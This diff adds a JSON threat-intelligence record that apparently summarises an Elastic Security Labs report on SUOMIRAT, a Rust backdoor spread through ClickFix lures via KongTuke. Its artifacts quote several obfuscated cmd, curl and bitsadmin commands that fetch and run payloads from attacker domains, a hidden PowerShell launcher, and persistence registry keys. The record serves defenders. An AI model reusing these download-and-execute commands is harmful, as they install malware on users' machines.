@@ -1,0 +1,97 @@
+{
+ "id": "2026-12-18-elastic-labs-suomirat-meet-the-rust-backdoor-distributed-via-kongtuke-with",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "SUOMIRAT: Meet the Rust backdoor distributed via KongTuke with worm capabilities",
+ "url": "https://www.elastic.co/security-labs/threat-command/suomirat-rust-backdoor-clickfix-kongtuke",
+ "published": "2026-12-18",
+ "summary": "Elastic Security Labs Threat Command tracks SUOMIRAT, a new Rust-based backdoor delivered via ClickFix lures using the traffic distribution system, KongTuke, in REF1732.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /v /c \"set y=//syncjob4080.com/ue/c/qLtL4hVr&set z=%PUBLIC%\\z.bat&for %o in (silent show-error location http1.1 ssl-no-revoke proxy-anyauth) do echo %~o>>!z!.cfg&for %c in (c?rl.?xe) do %c -K !z!.cfg -m90 -U : -o !z! https:!y!&!z!\"",
+   "program": "cmd.exe",
+   "section": "How the ClickFix infection chain with KongTuke works"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c start /wait /min cmd /c \"cd %APPDATA%\\Microsoft\\Windows\\Themes&(echo.url https://cdnbox7258.com/ue/c/Vp8d6FAo)|%WINDIR%\\System32\\curl.exe -K- -m90 -U SSL http1.1 -ssl-no-revoke --proxy-anyauth -oz.bat&z.bat\"",
+   "program": "cmd.exe",
+   "section": "How the ClickFix infection chain with KongTuke works"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c start \"\" /min cmd /c bitsadmin /transfer j https://linktrust1611.com/ue/c/4AVJfod7 \"%TEMP%\\4AVJfod7.cmd\" ^>\"%TEMP%\\b.log\" 2^>^&1 ^& \"%TEMP%\\4AVJfod7.cmd\"",
+   "program": "cmd.exe",
+   "section": "How the ClickFix infection chain with KongTuke works"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl.exe -sSL --http1.1 --ssl-no-revoke --max-time 90 -o vclreg.exe https://syncservice9638.com/ue/x/1NbFtKtI <nul",
+   "program": "curl.exe",
+   "section": "SUOMIRAT analysis"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl.exe -sSL --http1.1 --ssl-no-revoke --max-time 90 -o vclx370.bpl https://syncservice9638.com/ue/b/1NbFtKtI <nul",
+   "program": "curl.exe",
+   "section": "SUOMIRAT analysis"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU\\Software\\Microsoft\\IdentityCRL\\StoredIdentities",
+   "section": "Discovery / enumeration"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Start-Process -WindowStyle Hidden -FilePath 'powershell' -ArgumentList '-c','<generated bootstrap>'",
+   "section": "Phase 4 - Staging on writable share"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows",
+   "section": "Persistence"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKLM\\Software\\Microsoft\\Active Setup\\Installed Components",
+   "section": "Persistence"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Group",
+   "section": "Persistence"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Group",
+   "section": "Persistence"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Terminal Server\\Install\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+   "section": "Persistence"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+   "section": "Persistence"
+  }
+ ]
+}
